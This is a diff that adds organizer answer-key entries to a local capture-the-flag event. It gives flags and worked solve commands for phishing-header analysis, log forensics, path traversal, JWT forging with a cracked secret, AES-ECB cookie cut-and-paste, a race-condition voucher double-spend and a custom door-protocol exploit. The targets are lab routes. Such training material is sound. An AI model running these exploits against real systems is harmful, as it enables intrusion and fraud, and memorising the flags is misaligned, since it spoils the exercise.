@@ -1,6 +1,6 @@
 # Answer Key (organizer reference - not for participants)
 
-Full solve steps + flags for all 23 challenges. Replace `<ip>` with the LAN
+Full solve steps + flags for all 33 challenges. Replace `<ip>` with the LAN
 IP printed by `./event.sh up`. Tiered hints (for participants) live in
 `ctfd-import/challenges.yml`, not here.
 
@@ -198,6 +198,142 @@ unzip -P gherkin417 locked_briefcase.zip && cat briefcase_contents.txt
 ```
 The zip uses classic ZipCrypto, so `unzip`, 7-Zip and Windows Explorer all
 open it.
+
+---
+
+## Extras (board challenges 25-28)
+
+Appended at the end of `challenges.yml`, so they are board challenges 25-28.
+Story-free. The downloads are built by `python3 extras/generate_all.py`
+(standard library only, deterministic). File Clerk and Forged Badge are
+`/ch10` and `/ch11` in `webapp/app.py`.
+
+### 25. Phish Tank (`payroll_update.eml`) - `flag{tinkercorp-salary-check.example}`
+Red flags in the headers: `From:` is `payroll@tlnkercorp.example` (an `l`
+for the `i`), `Reply-To:` is a free-mail address, `Return-Path:` and the
+first `Received:` are a bulk mailer at 198.51.100.23, and
+`Authentication-Results:` has `spf=fail`, `dkim=none`, `dmarc=fail`. The
+passwords go wherever the attached form posts:
+```
+sed -n '/^Content-Disposition: attachment/,/^--/p' payroll_update.eml | grep -E '^[A-Za-z0-9+/=]+$' | base64 -d | grep action
+#   <form method="POST" action="https://tinkercorp-salary-check.example/collect.php">
+```
+Decoys: the logo and privacy links in the attachment point at the real
+`www.tinkercorp.example`. The harvest host is only inside the Base64, so
+`grep` on the raw file does not find it.
+
+### 26. Night Watch (`winlogon_events.jsonl`) - `flag{helpdesk_adm1n}`
+```
+grep '"EventID": 4625' winlogon_events.jsonl | grep -o '"IpAddress": "[^"]*"' | sort | uniq -c | sort -rn
+#   42 198.51.100.66   <- external; next is a staff typo at 5
+grep 198.51.100.66 winlogon_events.jsonl | grep -v 4625     # 02:16:40 4624 LogonType 10 as svc_backup
+grep '"EventID": 4720' winlogon_events.jsonl
+```
+A password spray over Remote Desktop (02:09-02:16, 7 usernames x 6 rounds)
+hits `svc_backup`. At 02:18 `svc_backup` creates `helpdesk_adm1n` (4720) and
+adds it to Administrators (4732). Decoys: o.brandt creates `p.menon` at 11:06
+in office hours; s.paul mistypes on the VPN at 23:41; the real backup job
+logs in as `svc_backup` from 10.20.0.8 at 01:00 and 04:00 (network logon,
+not RDP).
+
+### 27. File Clerk (`/ch10`) - `flag{d0t_d0t_sl4sh_3sc4p3s_th3_f0ld3r}`
+`changelog.txt` says the notes moved to `/srv/clerk/private/admin_notes.txt`;
+the not-found error shows the full path (`/srv/clerk/public/...`).
+```
+http://<ip>:5000/ch10/download?file=../private/admin_notes.txt
+```
+`../../../../etc/passwd` also works (fake file, for show). The "disk" is a
+dict in `app.py`: the path is normalised and looked up there, so nothing
+real is ever read.
+
+### 28. Forged Badge (`/ch11`, `wordlist.txt`, `jwt_starter.py`) - `flag{w34k_s3cr3ts_f0rg3_b4dg3s}`
+The `badge` cookie is an HS256 JWT, payload
+`{"sub":"visitor-0412","name":"Guest Visitor","role":"visitor"}`. The secret
+is `gubbrinmorwex99`, a word in the Crack the Hash `wordlist.txt`.
+```
+cp /challenges/jwt_starter.py /challenges/wordlist.txt ~ && cd ~
+# fill the blank with `word`, set NEW_ROLE = "admin"
+python3 jwt_starter.py "$(curl -sI http://10.10.10.11:5000/ch11 | grep -o 'badge=[^;]*' | cut -d= -f2)"
+curl -s -b "badge=<New badge>" http://10.10.10.11:5000/ch11 | grep flag
+```
+In a browser: DevTools, Application/Storage, Cookies, paste the new badge
+over the `badge` value, reload. `"alg": "none"` badges and edited payloads
+with the old signature are rejected.
+
+---
+
+## Hard (board challenges 29-33)
+
+Marked **Hard.** in their descriptions, 250-300 points, hints cost 15-50.
+Files come from `python3 extras/generate_all.py`. Cut & Paste and Double
+Spend are `/ch12` and `/ch13` in `webapp/app.py`; Lockpick is port 5151 in
+`recon/service.py`.
+
+### 29. Encoded Command (`sysmon_process.jsonl`) - `flag{3nc0d3d_tw1c3_st1ll_c4ught}`
+At 11:47 `WINWORD.EXE` opening `Invoice_TC-88213.docm` starts
+`powershell.exe -nop -w hidden -enc ...`, which then runs `whoami`,
+`net group "Domain Admins"`, `nltest` and `schtasks`.
+```
+grep WINWORD sysmon_process.jsonl | grep -o '\-enc [A-Za-z0-9+/=]*' | cut -d' ' -f2 | base64 -d | iconv -f UTF-16LE -t UTF-8 > stage1.txt
+grep -o "\$s='[^']*'" stage1.txt | cut -d"'" -f2 | base64 -d | gunzip     # $implant = 'flag{...}'
+```
+Decoys: `CcmExec.exe` runs `-EncodedCommand` twice (decodes to
+`Get-Service CcmExec ...`), and a scheduled task runs IT's `inventory.ps1`
+with plain `-File`. Stage 2 is inert (comments and variables only).
+
+### 30. Slow Leak (`dns_queries.log`) - `flag{dns_1s_4_l34ky_p1p3}`
+10.20.3.88 sends TXT queries `NNN-<30 base32 chars>.t.cdn-metrics.example`
+from 13:02, every 3-9 s, partly swapped and with 5 repeats.
+```
+grep cdn-metrics dns_queries.log | grep TXT | awk '{print $4}' | sort -u | cut -d. -f1 | cut -d- -f2 | tr -d '\n' | tr a-z A-Z | base32 -d
+```
+The result is `q4_payroll_summary.csv` with `# export key: flag{...}`.
+Decoys: `<32 hex>.avqs.av-vendor.example` antivirus lookups (random-looking
+but spread over many clients), and ordinary `static.cdn-metrics.example` A
+lookups from the same domain.
+
+### 31. Cut & Paste (`/ch12`, `ecb_helper.py`) - `flag{3cb_bl0cks_cut_4nd_p4st3d}`
+Cookie = hex(AES-128-ECB(`user=<name>&uid=<1000-9999>&role=guest` + PKCS#7));
+`&` and `=` are stripped from names.
+```
+python3 -i /challenges/ecb_helper.py
+>>> a = register("A" * 12)                           # [user=AAAAAAAAAAA][A&uid=NNNN&role=][guest+pad]
+>>> b = register("B" * 11 + "admin" + "\x0b" * 11)   # [user=BBBBBBBBBBB][admin+11x0b][...]
+>>> check(a[:32] + b[16:32])
+```
+A name of 43 A's shows two identical ciphertext blocks (the ECB tell).
+
+### 32. Double Spend (`/ch13`) - `flag{tw0_r3qu3sts_0n3_v0uch3r}`
+Redeem checks `redeemed`, sleeps 0.4 s ("payment gateway"), then credits and
+sets `redeemed`. Parallel requests all pass the check.
+```
+W=$(curl -s -o /dev/null -c - http://10.10.10.11:5000/ch13 | awk '$6 == "wallet" {print $7}')
+for i in 1 2 3 4; do curl -s -b wallet=$W -d code=WELCOME500 http://10.10.10.11:5000/ch13/redeem > /dev/null & done; wait
+curl -s -b wallet=$W -X POST http://10.10.10.11:5000/ch13/buy | grep flag
+```
+Wallets live in `/dev/shm/ch13_wallets.db` inside the webapp container
+(shared by the Gunicorn workers, gone on restart, pruned after 6 h). The slow
+step is capped at 3 at a time per worker, so racing never ties up every web
+thread; a "gateway busy" reply means try again with a new wallet.
+
+### 33. Lockpick (`door_capture.txt`, port 5151) - `flag{h4nd_r0ll3d_pr0t0c0l_p1ck3d}`
+Frame: `54 44` ("TD") | version `01` | command | sequence | length | payload |
+XOR of all previous bytes. Commands: 01 hello (name), 02 status, 03 open
+(token + door), 04 bye; replies set the high bit (81-84), errors are `ee`.
+The token in the hello reply is random per connection.
+```python
+import socket
+def f(cmd, seq, p):
+    b = b"TD" + bytes([1, cmd, seq, len(p)]) + p
+    x = 0
+    for c in b: x ^= c
+    return b + bytes([x])
+s = socket.create_connection(("10.10.10.10", 5151))
+s.sendall(f(1, 1, b"me")); token = s.recv(64)[6:-1]
+s.sendall(f(3, 2, token + b"server-room")); print(s.recv(128))
+```
+Errors are readable (`bad checksum or version`, `bad sequence number,
+expected N`, `bad session token`), which helps players debug.
 
 ---
 
